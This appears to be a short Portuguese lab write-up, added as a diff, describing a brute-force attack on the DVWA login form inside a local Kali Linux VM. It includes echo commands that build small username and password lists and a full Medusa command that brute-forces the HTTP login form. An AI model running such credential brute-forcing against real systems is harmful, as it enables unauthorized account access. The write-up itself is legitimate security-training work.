@@ -1,0 +1,15 @@
+Acessei o formulário WEB por: 192.168.56.101/dvwa/login.php no próprio navegador do Kali Linux em VM.
+
+Para realizar a automação dos ataques ao formulário WEB utilizei os nomes de usuário e as senhas presentes nos arquivos "users.txt" e "pass.txt";
+
+Usuários: user, msfadmin, admin e root
+Senhas: 123456, password, qwerty e msfadmin
+
+Comando para criação do arquivo de usuários: echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
+Comando para criação do arquivo de senhas: echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
+
+O brute force de combinações foi realizado através do comando:
+ medusa -h 192.168.56.101 -U users.txt -P pass.txt -M http \
+-m PAGE:'/dvwa/login.php' \
+-m FORM:'username=^USER^&password=^PASS^&Login=Login' \
+-m 'FAIL:Login failed' -t 6
